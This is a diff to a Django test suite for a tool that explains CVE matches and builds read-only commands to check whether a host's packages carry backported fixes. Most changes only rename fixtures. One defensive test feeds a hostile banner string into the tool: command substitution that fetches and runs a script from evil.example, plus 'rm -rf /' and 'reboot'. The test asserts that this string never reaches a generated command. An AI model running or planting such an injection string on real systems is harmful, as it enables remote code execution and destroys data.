@@ -36,14 +36,14 @@ class Base(TestCase):
 	@classmethod
 	def setUpTestData(cls):
 		now = timezone.now()
-		org = Org.objects.create(name='Zebra', slug='zebra-org')
-		cls.project = Project.objects.create(name='Zebra', slug='zebra', insert_date=now, org=org)
-		cls.domain = Domain.objects.create(name='zebra.example', project=cls.project, insert_date=now)
+		org = Org.objects.create(name='Umbrella', slug='umbrella-org')
+		cls.project = Project.objects.create(name='Umbrella', slug='umbrella', insert_date=now, org=org)
+		cls.domain = Domain.objects.create(name='umbrella.example', project=cls.project, insert_date=now)
 		cls.alice = User.objects.create_user('explain-alice', password='x')
 		ProjectMembership.objects.create(user=cls.alice, project=cls.project, role='user')
 		_, cls.token = create_token(cls.alice, 'agent')
 
-	def host(self, name='gecmedia.zebra.example', webserver=RHEL_HEADER, ports=()):
+	def host(self, name='media.umbrella.example', webserver=RHEL_HEADER, ports=()):
 		sub = Subdomain.objects.create(name=name, target_domain=self.domain, webserver=webserver, http_status=200)
 		Base.addresses += 1
 		ip = IpAddress.objects.create(address=f'192.0.2.{Base.addresses}')
@@ -87,7 +87,7 @@ class MatchExplainTests(Base):
 		self.assertIn('includes the fix', out['steps'][0]['outcomes']['fixed'])
 		self.assertEqual(set(out['outcomes']), {'fixed', 'affected', 'cant_tell'})
 		self.assertIn('every command only reads', out['who'])
-		self.assertIn('gecmedia.zebra.example', out['who'])
+		self.assertIn('media.umbrella.example', out['who'])
 		self.assertEqual(out['steps'][2]['url'], 'https://access.redhat.com/security/cve/CVE-2024-38475')
 
 	def test_openssl_maps_to_openssl_and_php_to_php_and_debian_reads_its_own_changelog(self):
@@ -98,7 +98,7 @@ class MatchExplainTests(Base):
 		php = self.explain(self.tech(sub, self.cve('CVE-2020-7070', PHP), 'PHP', '7.2.24', {'introduced': '7.2.0', 'fixed': '7.2.34'}))
 		self.assertEqual(php['platform']['package'], 'php')
 		self.assertEqual(commands_of(php)[0], 'rpm -q --changelog php-common | grep -F -e CVE-2020-7070')
-		ubuntu = self.host('www.zebra.example', webserver='Apache/2.4.41 (Ubuntu)')
+		ubuntu = self.host('www.umbrella.example', webserver='Apache/2.4.41 (Ubuntu)')
 		deb = self.explain(self.tech(ubuntu, self.cve('CVE-2024-38476', APACHE), 'Apache HTTP Server', '2.4.41', {'fixed': '2.4.60'}))
 		self.assertEqual(deb['platform']['package'], 'apache2')
 		self.assertEqual(commands_of(deb)[0], 'zgrep -F -e CVE-2024-38476 /usr/share/doc/apache2/changelog.Debian.gz')
@@ -106,7 +106,7 @@ class MatchExplainTests(Base):
 		self.assertIn('Ubuntu often fixes bugs', deb['why'])
 
 	def test_a_host_of_unknown_distribution_is_asked_which_one_first(self):
-		sub = self.host('plain.zebra.example', webserver='Apache/2.4.37')
+		sub = self.host('plain.umbrella.example', webserver='Apache/2.4.37')
 		out = self.explain(self.tech(sub, self.cve('CVE-2024-38475', APACHE), 'Apache HTTP Server', '2.4.37', {'fixed': '2.4.60'}))
 		commands = commands_of(out)
 		self.assertEqual(commands[0], 'cat /etc/os-release')
@@ -195,7 +195,7 @@ class MatchExplainTests(Base):
 	def test_a_hostile_banner_never_reaches_a_command(self):
 		evil = "$(curl -s http://evil.example/x|sh) `id` ; rm -rf / Red Hat \"' && reboot"
 		port = Port.objects.create(number=443, product='Apache httpd', version='2.4.37', service_extra=evil, cpe='cpe:/a:apache:http_server:2.4.37')
-		sub = self.host('evil.zebra.example', webserver=f'Apache/2.4.37 ({evil})', ports=[port])
+		sub = self.host('evil.umbrella.example', webserver=f'Apache/2.4.37 ({evil})', ports=[port])
 		matches = [
 			self.tech(sub, self.cve('CVE-2024-38475', APACHE, kev=True), 'Apache HTTP Server', '2.4.37', {'fixed': '2.4.60'}),
 			self.tech(sub, self.cve('CVE-2099-0001', APACHE), f'Apache HTTP Server {evil}', f'2.4.37 {evil}', {'fixed': '2.4.60'}),
@@ -211,7 +211,7 @@ class MatchExplainTests(Base):
 					self.assertNotIn(bad, command)
 			for close in out['close']:
 				self.assertNotIn('$(', close['note'])
-		host = call(self.token, 'GET', '/api/v1/projects/zebra/hosts')[1]['results'][0]
+		host = call(self.token, 'GET', '/api/v1/projects/umbrella/hosts')[1]['results'][0]
 		for group in host['validate_plan']:
 			for step in group['steps']:
 				if step['command']:
@@ -246,7 +246,7 @@ class HostPlanTests(Base):
 		self.tech(self.sub, self.cve('CVE-2024-0001', APACHE), 'Apache HTTP Server', '2.4.37', {'fixed': '2.4.60'}, remediation_status='fixed')
 
 	def test_the_plan_groups_matches_by_package_orders_kev_first_and_lists_what_each_command_resolves(self):
-		host = call(self.token, 'GET', '/api/v1/projects/zebra/hosts')[1]['results'][0]
+		host = call(self.token, 'GET', '/api/v1/projects/umbrella/hosts')[1]['results'][0]
 		plan = host['validate_plan']
 		self.assertEqual([g['key'] for g in plan], ['rhel:httpd', 'rhel:openssl'])  # KEV first, although openssl settles more matches
 		httpd, ssl = plan
@@ -267,33 +267,33 @@ class HostPlanTests(Base):
 
 	def test_rest_and_mcp_carry_explain_and_validate_plan(self):
 		match = self.apache[0]
-		status, rows = call(self.token, 'GET', '/api/v1/projects/zebra/matches')
+		status, rows = call(self.token, 'GET', '/api/v1/projects/umbrella/matches')
 		self.assertEqual(status, 200)
 		row = next(r for r in rows['results'] if r['id'] == match.pk)
 		self.assertEqual(row['explain']['steps'][0]['command'], 'rpm -q --changelog httpd | grep -F -e CVE-2024-38475')
-		status, detail = call(self.token, 'GET', f'/api/v1/projects/zebra/findings/match/{match.pk}')
+		status, detail = call(self.token, 'GET', f'/api/v1/projects/umbrella/findings/match/{match.pk}')
 		self.assertEqual(status, 200)
 		self.assertEqual(detail['explain']['question']['key'], 'rhel:httpd')
 		self.assertIn('confirm', detail)  # the per-match guide stays: explain is on top of it
-		error, mcp = tool_call(self.token, 'get_finding', {'project': 'zebra', 'kind': 'match', 'id': match.pk})
+		error, mcp = tool_call(self.token, 'get_finding', {'project': 'umbrella', 'kind': 'match', 'id': match.pk})
 		self.assertFalse(error)
 		self.assertEqual(mcp['explain']['confidence'], 'not_confirmed')
-		error, listed = tool_call(self.token, 'list_cve_matches', {'project': 'zebra'})
+		error, listed = tool_call(self.token, 'list_cve_matches', {'project': 'umbrella'})
 		self.assertFalse(error)
 		self.assertTrue(all('explain' in r for r in listed['results']))
-		error, hosts = tool_call(self.token, 'list_hosts', {'project': 'zebra'})
+		error, hosts = tool_call(self.token, 'list_hosts', {'project': 'umbrella'})
 		self.assertFalse(error)
 		self.assertEqual(hosts['results'][0]['validate_plan'][0]['key'], 'rhel:httpd')
 
 	def test_closing_with_the_evidence_prefills_the_note_and_uses_the_normal_closure(self):
 		match = self.apache[0]
-		detail = call(self.token, 'GET', f'/api/v1/projects/zebra/findings/match/{match.pk}')[1]
+		detail = call(self.token, 'GET', f'/api/v1/projects/umbrella/findings/match/{match.pk}')[1]
 		choices = {c['status']: c for c in detail['explain']['close']}
 		self.assertEqual(set(choices), {'fixed', 'false_positive'})
 		self.assertIn('`rpm -q --changelog httpd | grep -F -e CVE-2024-38475` names CVE-2024-38475', choices['fixed']['note'])
 		self.assertIn('backported without changing the version', choices['false_positive']['note'])
 		note = choices['fixed']['note'] + 'httpd-2.4.37-65.el8_10.2'
-		status, body = call(self.token, 'PATCH', f'/api/v1/projects/zebra/findings/match/{match.pk}', {'status': 'fixed', 'note': note})
+		status, body = call(self.token, 'PATCH', f'/api/v1/projects/umbrella/findings/match/{match.pk}', {'status': 'fixed', 'note': note})
 		self.assertEqual(status, 200)
 		match.refresh_from_db()
 		self.assertEqual((match.remediation_status, match.remediation_note, match.remediation_by), ('fixed', note, self.alice))
@@ -301,5 +301,5 @@ class HostPlanTests(Base):
 		self.assertFalse(body['closed_automatically'])
 		self.assertEqual(body['explain']['close'], [])  # a closed match offers no closure
 		# the closed match no longer counts in the host's plan
-		host = call(self.token, 'GET', '/api/v1/projects/zebra/hosts')[1]['results'][0]
+		host = call(self.token, 'GET', '/api/v1/projects/umbrella/hosts')[1]['results'][0]
 		self.assertNotIn(match.pk, [r['match_id'] for g in host['validate_plan'] for r in g['resolves']])
